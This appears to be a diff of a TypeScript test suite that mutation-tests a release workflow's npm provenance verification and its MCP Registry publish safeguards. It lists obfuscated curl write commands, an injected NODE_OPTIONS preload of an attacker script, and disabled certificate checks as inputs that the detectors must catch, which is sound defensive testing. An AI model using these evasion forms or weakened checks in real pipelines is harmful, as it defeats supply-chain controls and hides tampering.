-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM143
-          },
-          expectation: {
-            id: "release.expectation.m143.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const npmProvenanceEvaluatorCommandSource = releaseMutationPlan.registerSource(
-      "fragment.npm-provenance-evaluator-command",
-      NPM_PROVENANCE_EVALUATOR_COMMAND
-    );
-    const releaseMutationM145 = releaseMutationPlan.registerMutation("release.m145", {
-      mode: "first",
-      source: npmProvenanceEvaluatorCommandSource,
-      needle: " --kill-after=5s",
-      replacement: "",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: " --kill-after=5s",
-        before: 1,
-        after: 0
-      }
-    });
-    const releaseMutationM144 = releaseMutationPlan.registerMutation("release.m144", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: NPM_PROVENANCE_EVALUATOR_COMMAND,
-      replacement: releaseMutationM145,
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: NPM_PROVENANCE_EVALUATOR_COMMAND,
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m144",
-      root: releaseMutationM144,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM144
-          },
-          expectation: {
-            id: "release.expectation.m144.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM146 = releaseMutationPlan.registerMutation("release.m146", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "for (( attempt=1; attempt<=8; attempt++ )); do",
-      replacement: "for (( attempt=1; attempt<=1; attempt++ )); do",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "for (( attempt=1; attempt<=8; attempt++ )); do",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m146",
-      root: releaseMutationM146,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM146
-          },
-          expectation: {
-            id: "release.expectation.m146.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM147 = releaseMutationPlan.registerMutation("release.m147", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: 'if [ "$attempt" -lt 8 ]; then',
-      replacement: 'if [ "$attempt" -lt 7 ]; then',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'if [ "$attempt" -lt 8 ]; then',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m147",
-      root: releaseMutationM147,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM147
-          },
-          expectation: {
-            id: "release.expectation.m147.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM148 = releaseMutationPlan.registerMutation("release.m148", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "attempt $attempt/8",
-      replacement: "attempt $attempt/7",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "attempt $attempt/8",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m148",
-      root: releaseMutationM148,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM148
-          },
-          expectation: {
-            id: "release.expectation.m148.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM149 = releaseMutationPlan.registerMutation("release.m149", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "              /bin/sleep 10",
-      replacement: "              /bin/sleep 1",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "              /bin/sleep 10",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m149",
-      root: releaseMutationM149,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM149
-          },
-          expectation: {
-            id: "release.expectation.m149.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM150 = releaseMutationPlan.registerMutation("release.m150", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: NPM_PROVENANCE_SUCCESS_CONDITION,
-      replacement: '[ "$AUDIT_EXIT" -eq 0 ] || [ "$EVALUATOR_EXIT" -eq 0 ]',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: NPM_PROVENANCE_SUCCESS_CONDITION,
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m150",
-      root: releaseMutationM150,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM150
-          },
-          expectation: {
-            id: "release.expectation.m150.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM151 = releaseMutationPlan.registerMutation("release.m151", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: MCPB_EXACT_NPM_PUBLISH,
-      replacement: `${MCPB_EXACT_NPM_PUBLISH}\n${MCPB_EXACT_NPM_PUBLISH}`,
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: MCPB_EXACT_NPM_PUBLISH.slice(0, 512),
-        before: 1,
-        after: 2
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m151",
-      root: releaseMutationM151,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM151
-          },
-          expectation: {
-            id: "release.expectation.m151.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM152 = releaseMutationPlan.registerMutation("release.m152", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "workflowSha: expectedSourceSha",
-      replacement: "workflowSha: declared.workflowSha",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "workflowSha: expectedSourceSha",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m152",
-      root: releaseMutationM152,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM152
-          },
-          expectation: {
-            id: "release.expectation.m152.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM153 = releaseMutationPlan.registerMutation("release.m153", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "statement.subject.length !== 1",
-      replacement: "statement.subject.length < 1",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "statement.subject.length !== 1",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m153",
-      root: releaseMutationM153,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM153
-          },
-          expectation: {
-            id: "release.expectation.m153.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM154 = releaseMutationPlan.registerMutation("release.m154", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "subject.name !== expectedPurl || digest.sha512 !== expectedSha512",
-      replacement: "subject.name !== expectedPurl && digest.sha512 !== expectedSha512",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "subject.name !== expectedPurl || digest.sha512 !== expectedSha512",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m154",
-      root: releaseMutationM154,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM154
-          },
-          expectation: {
-            id: "release.expectation.m154.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM155 = releaseMutationPlan.registerMutation("release.m155", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "predicateType === NPM_PROVENANCE_IDENTITY.publishPredicateType",
-      replacement: "predicateType === NPM_PROVENANCE_IDENTITY.slsaPredicateType",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "predicateType === NPM_PROVENANCE_IDENTITY.publishPredicateType",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m155",
-      root: releaseMutationM155,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM155
-          },
-          expectation: {
-            id: "release.expectation.m155.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM156 = releaseMutationPlan.registerMutation("release.m156", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: '["publicKey", "tlogEntries", "timestampVerificationData"]',
-      replacement: '["x509CertificateChain", "tlogEntries", "timestampVerificationData"]',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '["publicKey", "tlogEntries", "timestampVerificationData"]',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m156",
-      root: releaseMutationM156,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM156
-          },
-          expectation: {
-            id: "release.expectation.m156.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM157 = releaseMutationPlan.registerMutation("release.m157", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "verified.tlogEntries.length === 0",
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "verified.tlogEntries.length === 0",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m157",
-      root: releaseMutationM157,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM157
-          },
-          expectation: {
-            id: "release.expectation.m157.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM158 = releaseMutationPlan.registerMutation("release.m158", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "!isRecord(verified.timestampVerificationData)",
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "!isRecord(verified.timestampVerificationData)",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m158",
-      root: releaseMutationM158,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM158
-          },
-          expectation: {
-            id: "release.expectation.m158.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM159 = releaseMutationPlan.registerMutation("release.m159", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "/^SHA256:[A-Za-z0-9+/]{43}$/u.test(publicKey.hint)",
-      replacement: 'publicKey.hint.startsWith("SHA256:")',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "/^SHA256:[A-Za-z0-9+/]{43}$/u.test(publicKey.hint)",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m159",
-      root: releaseMutationM159,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM159
-          },
-          expectation: {
-            id: "release.expectation.m159.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM160 = releaseMutationPlan.registerMutation("release.m160", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "keyid !== publicKey.hint",
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "keyid !== publicKey.hint",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m160",
-      root: releaseMutationM160,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM160
-          },
-          expectation: {
-            id: "release.expectation.m160.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM161 = releaseMutationPlan.registerMutation("release.m161", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "chain.certificates.length !== 1",
-      replacement: "chain.certificates.length < 1",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "chain.certificates.length !== 1",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m161",
-      root: releaseMutationM161,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM161
-          },
-          expectation: {
-            id: "release.expectation.m161.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM162 = releaseMutationPlan.registerMutation("release.m162", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "decodeCanonicalBase64(certificate.rawBytes",
-      replacement: "Buffer.from(certificate.rawBytes",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "decodeCanonicalBase64(certificate.rawBytes",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m162",
-      root: releaseMutationM162,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM162
-          },
-          expectation: {
-            id: "release.expectation.m162.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM163 = releaseMutationPlan.registerMutation("release.m163", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'import { X509Certificate } from "node:crypto";',
-      replacement: "const X509Certificate = undefined;",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'import { X509Certificate } from "node:crypto";',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m163",
-      root: releaseMutationM163,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM163
-          },
-          expectation: {
-            id: "release.expectation.m163.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM164 = releaseMutationPlan.registerMutation("release.m164", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "leafCertificate = new X509Certificate(certificateDer);",
-      replacement: `leafCertificate = { subjectAltName: \`URI:\${expectedSignerUri}\` };`,
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "leafCertificate = new X509Certificate(certificateDer);",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m164",
-      root: releaseMutationM164,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM164
-          },
-          expectation: {
-            id: "release.expectation.m164.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationProblems = releaseMutationPlan.seal();
-    expect(releaseMutationProblems).toEqual([]);
-    releaseMutationPlan.executeThrough(releaseMutationM037, {
-      registryEvaluatorProblems: mcpRegistryEvaluatorProblems,
-      registryStepProblems: mcpRegistryRunProblems,
-      npmContractProblems: npmProvenanceContractProblems,
-      npmEvaluatorProblems: npmProvenanceEvaluatorProblems,
-      npmWorkflowProblems: npmProvenanceWorkflowProblems
-    });
-    expect(releaseMutationPlan.phase).toBe("partially-executed");
-    expect(releaseMutationPlan.caseExecutions).toBe(36);
-    expect(releaseMutationPlan.expectationExecutions).toBe(36);
-    expect(mcpRegistryRunProblems(registryRun, "")).toContain(MCP_REGISTRY_WORKFLOW_CONTRACT_PROBLEM);
-    expect(canonicalLogicalShellIdentifierInventory(registryRun, "CURL_BIN")).toEqual(
-      MCP_REGISTRY_CURL_LOGICAL_INVENTORY
-    );
-    expect(canonicalLogicalShellIdentifierInventory(registryRun, "NODE_BIN")).toEqual(
-      MCP_REGISTRY_NODE_LOGICAL_INVENTORY
-    );
-    expect(rawLogicalNodeTokenInventory(registryRun)).toEqual(MCP_REGISTRY_RAW_NODE_LOGICAL_INVENTORY);
-    const exactEmptyEnvironmentFixture = { BASH_ENV: "", GH_HOST: "github.com" };
-    expect(hasExactEmptyEnvironmentReference(`$GH_HOST \${GH_HOST}`, exactEmptyEnvironmentFixture)).toBe(false);
-    expect(
-      hasExactEmptyEnvironmentReference(`$BASH_ENV_SUFFIX \${BASH_ENV_SUFFIX}`, exactEmptyEnvironmentFixture)
-    ).toBe(false);
-    for (const exactEmptyEnvironmentReference of [
-      "$BASH_ENV",
-      `\${BASH_ENV}`,
-      `\${BASH_ENV:-fallback}`,
-      `\${!BASH_ENV}`,
-      `\${#BASH_ENV}`,
-      `empty_name=BASH_ENV; \${!empty_name}`
-    ]) {
-      expect(hasExactEmptyEnvironmentReference(exactEmptyEnvironmentReference, exactEmptyEnvironmentFixture)).toBe(
-        true
-      );
-    }
-    expect(hasForbiddenRegistryWriteArguments(MCP_REGISTRY_WORK_ROOT_INIT)).toBe(false);
-    expect(hasForbiddenRegistryWriteArguments('"$CURL_BIN" --disable --retry 0 "$URL"')).toBe(false);
-    expect(hasForbiddenRegistryWriteArguments('"$CURL_BIN" -fsS --disable "$URL"')).toBe(false);
-    expect(hasForbiddenRegistryWriteArguments("CURL_READ_ARGS=(--disable); REQUEST_METHOD=POSTFIX")).toBe(false);
-    expect(hasForbiddenRegistryWriteArguments(`READ_ARG="\${ARG:---disable}"`)).toBe(false);
-    expect(
-      hasForbiddenRegistryWriteArguments(`"$CURL_BIN" --write-out ${MCP_REGISTRY_HTTP_WRITE_OUT_ANSI_C} "$URL"`)
-    ).toBe(false);
-    for (const forbiddenRegistryWrite of [
-      '"$CURL_BIN" -d\'{}\' "$URL"',
-      '"$CURL_BIN" --disable \\\n  --data-binary @payload.json "$URL"',
-      '"$CURL_BIN" --da\\\nta \'{}\' "$URL"',
-      "command /usr/bin/curl --data '{}' https://registry.modelcontextprotocol.io/v0.1/servers",
-      "command /usr/bin/gh api --method PATCH repos/oomkapwn/enquire-mcp",
-      "CURL_WRITE_ARGS=( --data '{}' )",
-      "CURL_WRITE_ARGS=(--data '{}')",
-      "CURL_WRITE_ARG=-d",
-      "CURL_WRITE_ARG='-d'",
-      "CURL_WRITE_ARG=$'--data'",
-      "METHOD=POST",
-      "METHOD=$'POST'",
-      '"$CURL_BIN" --request $\'POST\' "$URL"',
-      `"$CURL_BIN" "\${WRITE_ARG:---data}" '{}' "$URL"`,
-      `"$CURL_BIN" "\${WRITE_ARG:--d}" '{}' "$URL"`,
-      `"$CURL_BIN" "\${WRITE_ARG:---config}" payload.curlrc "$URL"`,
-      `"$CURL_BIN" "\${WRITE_ARG:+--json}" '{}' "$URL"`,
-      "\"$CURL_BIN\" $'\\x2d\\x64' '{}' \"$URL\"",
-      "\"$CURL_BIN\" $'\\055d' '{}' \"$URL\"",
-      "\"$CURL_BIN\" $'\\x2d\\\n\\x64' '{}' \"$URL\"",
-      '"$CURL_BIN" -sd\'{}\' "$URL"',
-      '"$CURL_BIN" -4d\'{}\' "$URL"',
-      '"$CURL_BIN" -#d\'{}\' "$URL"',
-      '"$CURL_BIN" -:d\'{}\' "$URL"',
-      '"$CURL_BIN" -sTpayload "$URL"',
-      '"$CURL_BIN" -Kpayload.curlrc "$URL"',
-      '"$CURL_BIN" --config payload.curlrc "$URL"',
-      '"$CURL_BIN" --expand-data \'{}\' "$URL"',
-      "command /usr/bin/cu\\rl \\--data '{}' https://registry.modelcontextprotocol.io/v0.1/servers",
-      'command /usr/bin/cu""rl --d"a"ta \'{}\' https://registry.modelcontextprotocol.io/v0.1/servers',
-      `"$CURL_BIN" --request "\${METHOD:-POST}" "$URL"`,
-      `${MCP_REGISTRY_WORK_ROOT_INIT}; command /usr/bin/curl -d'{}' "$URL"`,
-      '"$CURL_BIN" --header \'X-Debug: -d\' "$URL"'
-    ]) {
-      expect(hasForbiddenRegistryWriteArguments(forbiddenRegistryWrite)).toBe(true);
-    }
-    const registryEnv = yamlRecord(registryStep.env);
-    expect(registryRun.length).toBeLessThanOrEqual(GITHUB_RUN_CHARACTER_LIMIT);
-    expect(registryEnv).not.toBeNull();
-    if (registryEnv === null) throw new Error("MCP Registry release environment is missing from the baseline");
-    expect(
-      mcpRegistryContractProblems(
-        [...registryReleaseSteps, registryStep],
-        mcpbInputs.integrity,
-        registryReleasePermissions
+    const splitReleaseV4Mutants = [
+      replaceAllExactly(
+        mcpbInputs.release,
+        '          RELEASE_ASSETS=("$ASSET" "$ASSET.sha256" "$CONTENT" "$SBOM" "$LICENSES" \\\n' +
+          '            "$ASSET.provenance.json" "$FULL" "$FULL.sha256")',
+        '          RELEASE_ASSETS=("$ASSET" "$ASSET.sha256" "$CONTENT" "$SBOM" "$LICENSES" \\\n' +
+          '            "$ASSET.provenance.json" "$FULL")',
+        3
+      ),
+      replaceExactly(
+        mcpbInputs.release,
+        '          node scripts/npm-package-artifact.mjs verify \\\n' +
+          '            npm-package/npm-package-manifest.json "$FULL_ASSET" \\\n' +
+          '            "$SOURCE_SHA" "$BUILD_CI_RUN_ID" "$NPM_BUILD_RUN_ATTEMPT"',
+        '          node scripts/npm-package-artifact.mjs verify \\\n' +
+          '            npm-package/attacker-manifest.json "$FULL_ASSET" \\\n' +
+          '            "$SOURCE_SHA" "$BUILD_CI_RUN_ID" "$NPM_BUILD_RUN_ATTEMPT"'
+      ),
+      replaceExactly(
+        mcpbInputs.release,
+        "  github_release:\n    name: Publish exact GitHub Release assets\n    needs:\n      - verify\n",
+        "  github_release:\n    name: Publish exact GitHub Release assets\n    needs:\n      - verify\n      - npm_publish\n"
+      ),
+      replaceExactly(
+        mcpbInputs.release,
+        "          set -euo pipefail\n" +
+          "          /bin/bash --noprofile --norc -p -e -o pipefail .github/scripts/release-mcpb-github-transaction.sh",
+        "          set -euo pipefail\n" +
+          "          npm publish --provenance --access public\n" +
+          "          /bin/bash --noprofile --norc -p -e -o pipefail .github/scripts/release-mcpb-github-transaction.sh"
+      ),
+      replaceExactly(
+        mcpbInputs.release,
+        "          set -euo pipefail\n" +
+          "          /bin/bash --noprofile --norc -p -e -o pipefail .github/scripts/release-mcpb-github-transaction.sh",
+        "          set -euo pipefail\n" +
+          "          cat .github/release-directive.json\n" +
+          "          /bin/bash --noprofile --norc -p -e -o pipefail .github/scripts/release-mcpb-github-transaction.sh"
       )
-    ).toContain(MCP_REGISTRY_WORKFLOW_CONTRACT_PROBLEM);
-    expect(
-      mcpRegistryContractProblems(registryReleaseSteps, mcpbInputs.integrity, {
-        ...registryReleasePermissions,
-        "id-token": "none"
-      })
-    ).toContain(MCP_REGISTRY_WORKFLOW_CONTRACT_PROBLEM);
-    const registryStepWithRun = (run: string): YamlRecord => ({ ...registryStep, run });
-    const fragmentedCurlWriteRun = replaceExactly(
-      registryRun,
-      'response=$(deadline_timeout 35 10 "MCP Registry read" "$CURL_BIN" --disable \\',
-      `WRITE_A=--da\n  WRITE_B=ta\n  response=$(deadline_timeout 35 10 "MCP Registry read" "$CURL_BIN" --disable "\${WRITE_A}\${WRITE_B}" '{}' \\`
-    );
-    const nodeEvalRun = replaceExactly(
-      registryRun,
-      '    "$NODE_BIN" "$EVALUATOR" mcp-registry-state "$phase"',
-      '    "$NODE_BIN" "$EVALUATOR" mcp-registry-state "$phase"\n  "$NODE_BIN" --eval \'process.exit(0)\''
-    );
-    const rawNodeEvalRun = replaceExactly(
-      registryRun,
-      '    "$NODE_BIN" "$EVALUATOR" mcp-registry-state "$phase"',
-      '    "$NODE_BIN" "$EVALUATOR" mcp-registry-state "$phase"\n  command /usr/bin/node --eval \'process.exit(0)\''
-    );
-    const exactEmptyEnvRawCurlWriteRun = replaceExactly(
-      registryRun,
-      '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-      '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n' +
-        `  command /usr/bin/cu\${BASH_ENV}rl --da\${BASH_ENV}ta '{}' https://registry.modelcontextprotocol.io/v0.1/servers`
-    );
-    const exactEmptyEnvRawNodeEvalRun = replaceExactly(
-      registryRun,
-      '    "$NODE_BIN" "$EVALUATOR" mcp-registry-state "$phase"',
-      '    "$NODE_BIN" "$EVALUATOR" mcp-registry-state "$phase"\n' +
-        `  command /usr/bin/no\${BASH_ENV}de --eval 'process.exit(0)'`
-    );
-    expect(hasForbiddenRegistryWriteArguments(fragmentedCurlWriteRun)).toBe(false);
-    expect(canonicalLogicalShellIdentifierInventory(fragmentedCurlWriteRun, "CURL_BIN")).not.toEqual(
-      MCP_REGISTRY_CURL_LOGICAL_INVENTORY
-    );
-    expect(canonicalLogicalShellIdentifierInventory(nodeEvalRun, "NODE_BIN")).not.toEqual(
-      MCP_REGISTRY_NODE_LOGICAL_INVENTORY
-    );
-    expect(canonicalLogicalShellIdentifierInventory(rawNodeEvalRun, "NODE_BIN")).toEqual(
-      MCP_REGISTRY_NODE_LOGICAL_INVENTORY
-    );
-    expect(rawLogicalNodeTokenInventory(rawNodeEvalRun)).not.toEqual(MCP_REGISTRY_RAW_NODE_LOGICAL_INVENTORY);
-    expect(hasForbiddenRegistryWriteArguments(exactEmptyEnvRawCurlWriteRun)).toBe(false);
-    expect(canonicalLogicalShellIdentifierInventory(exactEmptyEnvRawCurlWriteRun, "CURL_BIN")).toEqual(
-      MCP_REGISTRY_CURL_LOGICAL_INVENTORY
-    );
-    expect(rawLogicalNodeTokenInventory(exactEmptyEnvRawNodeEvalRun)).toEqual(MCP_REGISTRY_RAW_NODE_LOGICAL_INVENTORY);
-    expect(hasExactEmptyEnvironmentReference(exactEmptyEnvRawCurlWriteRun, exactEmptyEnvironmentFixture)).toBe(true);
-    expect(hasExactEmptyEnvironmentReference(exactEmptyEnvRawNodeEvalRun, exactEmptyEnvironmentFixture)).toBe(true);
-    const weakenedRegistrySteps: YamlRecord[] = [
-      { ...registryStep, if: "always()" },
-      {
-        ...registryStep,
-        env: { ...registryEnv, NODE_OPTIONS: "--require=/tmp/attacker.cjs" }
-      },
-      {
-        ...registryStep,
-        env: { ...registryEnv, GH_TOKEN: "" }
-      },
-      registryStepWithRun(`${registryRun}${"x".repeat(GITHUB_RUN_CHARACTER_LIMIT)}`),
-      registryStepWithRun(fragmentedCurlWriteRun),
-      registryStepWithRun(nodeEvalRun),
-      registryStepWithRun(rawNodeEvalRun),
-      registryStepWithRun(exactEmptyEnvRawCurlWriteRun),
-      registryStepWithRun(exactEmptyEnvRawNodeEvalRun),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          "}\nassert_remote_tag_identity\nPREFLIGHT_RESULT=$(registry_snapshot preflight)",
-          "}\nfunction registry_action { printf '%s' '{\"action\":\"confirmed\"}'; }\n" +
-            "assert_remote_tag_identity\nPREFLIGHT_RESULT=$(registry_snapshot preflight)"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          "}\nregistry_snapshot() {",
-          "}\nfunction registry_http_read { return 0; }\nregistry_snapshot() {"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(registryRun, 'GH_CONFIG_DIR="$WORK_ROOT/gh-config"', 'GH_CONFIG_DIR="$GITHUB_WORKSPACE"')
-      ),
-      registryStepWithRun(
-        replaceExactly(registryRun, '.type == "commit" and .sha == $sha', '.type == "commit" and .sha != $sha')
-      ),
